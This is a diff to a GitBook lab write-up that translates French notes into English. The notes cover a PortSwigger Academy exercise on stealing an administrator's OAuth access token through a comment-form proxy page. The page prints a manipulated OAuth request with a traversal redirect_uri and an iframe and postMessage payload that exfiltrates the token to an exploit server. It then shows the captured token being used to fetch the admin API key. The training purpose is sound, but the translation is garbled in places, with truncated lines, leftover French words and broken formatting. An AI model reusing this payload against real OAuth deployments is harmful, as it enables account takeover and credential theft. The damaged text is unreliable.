@@ -1,33 +1,52 @@
 ---
+description: >-
+  OAuth Access Token Theft via Proxy Page notes for PortSwigger Web Security Academy labs, including exploitation workflow, payload testing, Burp Suite validation, and remediation context.
 icon: key
+layout:
+  width: default
+  title:
+    visible: true
+  description:
+    visible: false
+  tableOfContents:
+    visible: true
+  outline:
+    visible: true
+  pagination:
+    visible: false
+  metadata:
+    visible: true
+  tags:
+    visible: true
+  actions:
+    visible: true
 ---
+# OAuth Access Token Theft via Proxy Page
 
-# Vol de jeton d’accès OAuth via une page proxy
-
-### Stealing OAuth access tokens via a proxy page
+### Stealing OAuth Access Tokens via a Proxy Page
 
 {% embed url="https://portswigger.net/web-security/oauth/lab-oauth-stealing-oauth-access-tokens-via-a-proxy-page" %}
 
-**Objectif du laboratoire**
+**Lab objective**
 
-Ce laboratoire met en œuvre un service OAuth permettant l’authentification via un réseau social.\
-Une validation insuffisante côté fournisseur OAuth permet de **rediriger le jeton d’accès vers une page arbitraire de l’application cliente**.
+This lab implements an OAuth service allowing authentication via a social network. \
+Insufficient vendor-side validation OAuth allows us to **direct the access token to an arbitrary page of the client application**.
 
-L’objectif est :
+The objective is:
 
-* d’identifier **une vulnérabilité secondaire** dans l’application cliente,
-* de l’utiliser comme **page proxy** pour exfiltrer le jeton d’accès OAuth de l’administrateur,
-* puis d’utiliser ce jeton pour récupérer **l’API key de l’admin**.
+* identify **a secondary vulnerability** in the client application,
+* to use as **proxy page** to exfil the administrator's OAuth access token,
+* and then use this token to recover **l
 
-> L’administrateur ouvrira tout contenu envoyé depuis le serveur d’exploitation et dispose déjà d’une session OAuth active.
+" The administrator will open any content sent from the operating server and already has an active OAuth session.
 
 <figure><img src="../../.gitbook/assets/{B8CCF97D-A27D-40B7-B687-85D1F289C7FB}.png" alt=""><figcaption></figcaption></figure>
 
-**Analyse de l’application cliente**
+** Client application analysis**
 
-On observe une **zone de commentaires** sous les articles du blog.
+A ** comment area** is observed under blog articles.
 
-Lors du chargement du formulaire de commentaire, une requête GET est envoyée vers
+When loading the comment form, a GET request is sent to
 
 ```http
 GET /post/comment/comment-form
@@ -35,7 +54,7 @@ GET /post/comment/comment-form
 
 <figure><img src="../../.gitbook/assets/{46A50EAB-5BE1-43E5-ACED-1477BC0A8E01}.png" alt=""><figcaption></figcaption></figure>
 
-Le formulaire est chargé dans une **iframe**, ce qui est visible dans le code source de la page du post :
+The form is loaded into a **iframe**, which is visible in the source code of the post page:
 
 {% code overflow="wrap" %}
 ```javascript
@@ -45,9 +64,9 @@ Le formulaire est chargé dans une **iframe**, ce qui est visible dans le code s
 
 <figure><img src="../../.gitbook/assets/{5044D36A-98B8-4625-AD8D-8CCF69920803}.png" alt=""><figcaption></figcaption></figure>
 
-**Comportement JavaScript intéressant**
+**Interesting JavaScript behaviour**
 
-Le formulaire embarque un script JavaScript révélateur :
+The form takes in a revealing JavaScript script:
 
 ```javascript
 <script>
@@ -67,39 +86,39 @@ Le formulaire embarque un script JavaScript révélateur :
 
 <figure><img src="../../.gitbook/assets/{277F316A-6093-4416-A3FE-284C4B4F0E3E}.png" alt=""><figcaption></figcaption></figure>
 
-Points clés :
+Key Points:
 
-* Le script **lit le fragment URL (`#`)**.
-* Il envoie son contenu à la page parente via `postMessage`.
-* Cela permet de **faire remonter un jeton OAuth présent dans le fragment**.
+* The script ** reads the URL fragment (`#`)**.
+* It sends its content to the parent page via `postMessage`.
+* This makes it possible to *make an OAuth token present in the fragment**.
 
-Le formulaire de commentaire peut donc servir de **page proxy**.
+The comment form can therefore be used as **proxy page**.
 
 **Exploitation via OAuth (flux implicite)**
 
-On modifie la redirection OAuth pour pointer vers le formulaire de commentaire :
+The OAuth redirect is modified to point to the comment form:
 
 ```bash
 /../post/comment/comment-form
 ```
 
-Exemple de requête OAuth manipulée :
+Example of a handled OAuth query:
 
 ```bash
-GET /auth?client_id=bovgn6pnqo8u6y8pbvfsg&redirect_uri=https://0af800750488e51e80e41cce000900fd.web-security-academy.net/oauth-callback../post/comment/comment-form&response_type=token&nonce=-1640208972&scope=openid%20profile%20email 
+GET /auth?client_id=bovgn6pnqo8u6y8pbvfsg&redirect_uri=https://0af800750488e51e80e41cce000900fd.web-security-academy.net/oauth-callback../post/comment/comment-form&response_type=token&nonce=-1640208972&scope=openid%20profile%20email
 ```
 
-Après authentification, le serveur OAuth redirige vers :
+After authentication, the OAuth server redirects to:
 
 * /post/comment/comment-form#access\_token=ykNiftpsUeqLcCU-YsLcTQV40mETdrpdDeEIn8TpxFU
 
-Le **jeton est donc exposé dans le fragment URL**, puis transmis au parent via `postMessage`.
+The **jeton is therefore exposed in the URL fragment** and then transmitted to the parent via `postMessage`.
 
 <figure><img src="../../.gitbook/assets/{451D0316-C55E-4EE9-9BA2-A55D94E2A028}.png" alt=""><figcaption></figcaption></figure>
 
-**Payload envoyé à la victime**
+**Payload sent to victim**
 
-Depuis le serveur d’exploitation, on envoie le contenu suivant :
+From the operating server, we send the following content:
 
 ```javascript
 <iframe src="https://oauth-0a65002f03f8a82f809a152b022a0086.oauth-server.net/auth?client_id=ie5f3rgr0m9qqnl0phsts&redirect_uri=https://0a8100e3034ba84780b9171a008800f5.web-security-academy.net/oauth-callback/../post/comment/comment-form&response_type=token&nonce=-191514846&scope=openid%20profile%20email">
@@ -115,14 +134,14 @@ window.addEventListener('message', function(e) {
 
 Fonctionnement :
 
-* L’iframe déclenche le flux OAuth implicite.
-* Le jeton est injecté dans le fragment URL.
-* Le formulaire de commentaire l’envoie via `postMessage`.
-* Le script le capture et l’exfiltre vers le serveur d’exploitation.
+* Liframe triggers the implicit OAuth flow.
+* The token is injected into the URL fragment.
+* The comment form sent via `postMessage`.
+* The script captures it and exfils it to the operating server.
 
-**Récupération du jeton**
+**Token recovery**
 
-Dans les logs du serveur d’exploitation, on observe :
+In the operating server logs:
 
 {% code overflow="wrap" %}
 ```bash
@@ -132,15 +151,15 @@ Dans les logs du serveur d’exploitation, on observe :
 
 <figure><img src="../../.gitbook/assets/{C16C0546-3E15-426D-9EE0-B65DFFDA5448}.png" alt=""><figcaption></figcaption></figure>
 
-Après décodage URL, le jeton est :
+After decoding URL, the token is:
 
 * 0PVBpvJwVQWGtaF7uKFUxCNLayxgK5pbFrUPdEwZ5Qn
 
 <figure><img src="../../.gitbook/assets/{B2442F71-5C65-4ADA-9B16-D0D916221B8F}.png" alt=""><figcaption></figcaption></figure>
 
-**Accès à l’API avec le jeton volé**
+**Access to API with stolen token**
 
-On utilise le jeton pour appeler l’endpoint `/me` du fournisseur OAuth
+The token is used to call the OAuth supplier `/me` endpoint
 
 ```http
 GET /me HTTP/2
@@ -149,7 +168,7 @@ Authorization: Bearer 0PVBpvJwVQWGtaF7uKFUxCNLayxgK5pbFrUPdEwZ5Qn
 Content-Type: application/json
 ```
 
-Réponse
+Answer
 
 {% code overflow="wrap" expandable="true" %}
 ```json
@@ -165,8 +184,8 @@ Réponse
 
 <figure><img src="../../.gitbook/assets/{FEEDA113-9351-41C5-94B3-E9C0687FA240}.png" alt=""><figcaption></figcaption></figure>
 
-**Résultat**
+**Result**
 
-* Le jeton OAuth de l’administrateur a été volé.
-* L’API key administrateur a été récupérée.
-* Le laboratoire est validé avec succès.
+* The administrator's OAuth token was stolen.
+* API key administrator was recovered.
+* The lab is successfully validated.
